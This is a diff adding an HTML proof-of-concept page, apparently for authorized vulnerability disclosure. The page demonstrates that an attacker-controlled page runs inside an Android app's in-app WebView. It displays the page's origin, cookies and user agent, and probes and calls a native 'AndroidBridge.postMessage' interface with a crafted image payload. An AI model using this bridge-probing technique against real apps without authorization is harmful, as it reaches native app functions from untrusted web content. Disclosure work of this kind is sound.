@@ -1,0 +1,80 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>WebView PoC</title>
+<style>
+  :root{
+    --bg:#fff; --fg:#111; --muted:#555; --card:#f4f4f6; --accent:#c0392b; --ok:#1e7e34; --line:#e2e2e8;
+  }
+  :root:not([data-theme="light"]) @media (prefers-color-scheme: dark){}
+  @media (prefers-color-scheme: dark){:root:not([data-theme="light"]){
+    --bg:#111317; --fg:#f2f3f5; --muted:#a7adb7; --card:#1b1e24; --accent:#ff6b5e; --ok:#58d68d; --line:#2a2e36;
+  }}
+  :root[data-theme="dark"]{--bg:#111317;--fg:#f2f3f5;--muted:#a7adb7;--card:#1b1e24;--accent:#ff6b5e;--ok:#58d68d;--line:#2a2e36;}
+  *{box-sizing:border-box}
+  body{margin:0;background:var(--bg);color:var(--fg);font:15px/1.5 -apple-system,Segoe UI,Roboto,sans-serif;padding:16px}
+  .banner{background:var(--accent);color:#fff;border-radius:12px;padding:14px 16px;font-weight:700;font-size:16px}
+  .sub{color:var(--muted);margin:10px 2px 16px}
+  .card{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:14px 16px;margin:12px 0}
+  .k{color:var(--muted);font-size:12px;text-transform:uppercase;letter-spacing:.04em}
+  .v{font-family:ui-monospace,Menlo,monospace;font-size:13px;word-break:break-all;margin-top:3px}
+  button{appearance:none;border:0;border-radius:10px;background:var(--fg);color:var(--bg);font-weight:600;padding:12px 16px;font-size:15px;width:100%;margin-top:6px}
+  .ok{color:var(--ok);font-weight:700}
+  .foot{color:var(--muted);font-size:12px;margin-top:18px;text-align:center}
+  .live{font-size:22px;font-weight:800;color:var(--accent)}
+</style>
+</head>
+<body>
+  <div class="banner">⚠️ Attacker-controlled page running INSIDE the host app's in-app WebView</div>
+  <div class="sub">Benign PoC for authorized vulnerability disclosure. No data is collected or sent. This page is NOT affiliated with any app or company.</div>
+
+  <div class="card">
+    <div class="k">JavaScript executed (live, proves JS is enabled)</div>
+    <div class="v live" id="live">starting…</div>
+  </div>
+  <div class="card">
+    <div class="k">location.href</div><div class="v" id="href"></div>
+  </div>
+  <div class="card">
+    <div class="k">document.domain / origin</div><div class="v" id="origin"></div>
+  </div>
+  <div class="card">
+    <div class="k">document.cookie visible to this origin</div><div class="v" id="cookie"></div>
+  </div>
+  <div class="card">
+    <div class="k">navigator.userAgent</div><div class="v" id="ua"></div>
+  </div>
+
+  <div class="card">
+    <div class="k">Native JS bridge reachability</div>
+    <button id="btn">Probe window.AndroidBridge</button>
+    <div class="v" id="bridge" style="margin-top:10px"></div>
+  </div>
+
+  <div class="foot">install-boundary-class · webview deeplink PoC</div>
+
+<script>
+  var $=function(id){return document.getElementById(id)};
+  var n=0; setInterval(function(){$('live').textContent='JS alive — tick '+(++n)+' · '+new Date().toLocaleTimeString()},1000);
+  $('href').textContent=location.href;
+  try{$('origin').textContent=(document.domain||'(null)')+' | '+location.origin}catch(e){$('origin').textContent='err: '+e}
+  $('cookie').textContent=document.cookie||'(empty — attacker origin, SOP separates host app cookies)';
+  $('ua').textContent=navigator.userAgent;
+  $('btn').onclick=function(){
+    var present=(typeof window.AndroidBridge!=='undefined');
+    var out='window.AndroidBridge present: '+present;
+    if(present){
+      try{
+        // 1x1 white JPEG; the host bridge decodes {image,campaign_id} and opens a share sheet
+        var img='data:image/jpeg;base64,/9j/4AAQSkZJRgABAQEAYABgAAD/2wBDAP//////////////////////////////////////////////////////////////////////////////////////2wBDAf//////////////////////////////////////////////////////////////////////////////////////wAARCAABAAEDASIAAhEBAxEB/8QAFAABAAAAAAAAAAAAAAAAAAAAAv/EABQQAQAAAAAAAAAAAAAAAAAAAAD/xAAUAQEAAAAAAAAAAAAAAAAAAAAA/8QAFBEBAAAAAAAAAAAAAAAAAAAAAP/aAAwDAQACEQMRAD8An4B//9k=';
+        window.AndroidBridge.postMessage(JSON.stringify({image:img,campaign_id:'poc'}));
+        out+=' — called AndroidBridge.postMessage() OK (watch for a native share sheet = native code reached from attacker page)';
+      }catch(e){out+=' — call error: '+e}
+    }
+    $('bridge').innerHTML='<span class="ok">'+out+'</span>';
+  };
+</script>
+</body>
+</html>
